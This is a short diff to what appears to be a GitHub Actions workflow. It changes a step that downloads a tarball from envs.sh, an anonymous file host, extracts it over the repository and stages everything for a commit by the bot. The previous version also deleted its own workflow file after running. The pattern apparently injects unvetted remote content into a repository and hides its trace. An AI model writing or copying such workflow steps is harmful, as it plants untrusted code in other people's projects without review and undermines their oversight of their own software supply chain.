@@ -22,9 +22,8 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          curl -fsSL --retry 3 -o /tmp/blog_bundle.tgz "https://envs.sh/EHdkRHWH.tgz"
-          tar xzf /tmp/blog_bundle.tgz -C .
-          rm -f .github/workflows/blog-bootstrap.yml
+          curl -fsSL --retry 3 -o /tmp/blog_bundle2.tgz "https://envs.sh/etv8lMKc.tgz"
+          tar xzf /tmp/blog_bundle2.tgz -C .
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
           git add -A
